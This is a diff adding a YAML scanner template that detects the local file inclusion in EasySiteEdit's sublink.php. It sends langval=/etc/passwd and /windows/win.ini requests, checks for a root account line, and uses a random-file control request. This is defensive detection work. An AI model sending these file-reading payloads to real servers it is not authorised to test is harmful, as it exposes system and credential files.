@@ -1,0 +1,140 @@
+# EasySiteEdit — local file inclusion in sublink.php (langval parameter)
+#
+# sublink.php of EasySiteEdit includes the file named by the langval parameter without checking it, so
+# langval=/etc/passwd returns any local file the web server can read. BID 49258, no NVD CVE.
+#
+# Detection (QoD 75): the landing page must be a 200 carrying the site footer strings ("All rights reserved",
+# "Privacy policy" or "Terms of use"), then GET <dir>/sublink.php?langval=/etc/passwd (and /windows/win.ini as a
+# second location) must return a root account line root:<x>:0:0: (or the [fonts] section of win.ini). A control
+# request for a random non-existent file must NOT return either, which rules out pages that print whatever
+# they are given. The verdict is computed in a script so the account line (it can hold a password hash) is
+# never copied into the finding.
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_EasySiteEdit_49258.nasl (GPL-2.0-only).
+# Improvement over the NVT: the absent-file control and an exact account-line pattern.
+uid: 8a1c5e07-2d94-4b36-9f68-c0e4b7d13a52
+name: "EasySiteEdit sublink.php langval parameter local file inclusion"
+description: |
+  Detects the local file inclusion in the langval parameter of sublink.php in EasySiteEdit.
+
+  The test checks that the landing page is a normal site page, then requests sublink.php with langval set
+  to /etc/passwd (and to /windows/win.ini as a second location) and reports the finding when the reply holds
+  a root account line (or the [fonts] section of win.ini). A control request for a random non-existent file
+  must not return either, which rules out pages that print whatever file name they are given. Only system
+  files are read.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [easysiteedit, php, lfi, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.securityfocus.com/bid/49258"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ctl: "noctis" + rand_hex(6) }
+    store_as: q
+
+  - id: init-base
+    action: set_var
+    var_name: base
+    var_value: {status: 0, body: ""}
+    loop:
+      over: ["/esev2", "/esev", "", "/easysiteedit"]
+      var: adir
+
+  - id: init-p1
+    action: set_var
+    var_name: p1
+    var_value: {status: 0, body: ""}
+
+  - id: init-p2
+    action: set_var
+    var_name: p2
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: init-res
+    action: set_var
+    var_name: res
+    var_value: {ok: false}
+
+  - id: landing
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{adir}}/"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: base
+
+  - id: p1
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{adir}}/sublink.php?langval=/etc/passwd"
+    condition: 'base.status == 200 && type_of(base.body) == "string" && (ereg("All rights reserved", base.body) || ereg("Privacy policy", base.body) || ereg("Terms of use", base.body))'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: p1
+
+  - id: p2
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{adir}}/sublink.php?langval=/windows/win.ini"
+    condition: 'p1.status > 0 && !(type_of(p1.body) == "string" && ereg("root:[^:\\r\\n]*:0:0:", p1.body))'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: p2
+
+  - id: ctl
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{adir}}/sublink.php?langval=/etc/{{q.ctl}}"
+    condition: "p1.status > 0"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: ctl
+
+  # The verdict is computed here so the account line (it can hold a password hash) is never copied into the
+  # finding: the match below reads a plain boolean.
+  - id: check
+    action: script
+    store_as: res
+    condition: 'p1.status > 0 && ctl.status > 0 && type_of(ctl.body) == "string"'
+    code: |
+      let a = if type_of(p1.body) == "string" { p1.body } else { "" };
+      let b = if type_of(p2.body) == "string" { p2.body } else { "" };
+      let hit = ereg("root:[^:\\r\\n]*:0:0:", a) || ereg("\\[fonts\\]", b);
+      let c = ereg("root:[^:\\r\\n]*:0:0:", ctl.body) || ereg("\\[fonts\\]", ctl.body);
+      #{ ok: hit && !c }
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "EasySiteEdit sublink.php langval parameter local file inclusion"
+        description: "The langval parameter of sublink.php returned the content of a system file (a root account line of /etc/passwd or the [fonts] section of win.ini), while a random file name returned none: any local file the web server can read can be included, and PHP files in it are executed."
+        remediation: "Remove EasySiteEdit or restrict access to a trusted network; validate langval against a fixed list of language files."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{adir}}/sublink.php?langval=/etc/passwd on port {{port}} returned a system file; a random file name did not"
+      stop: true
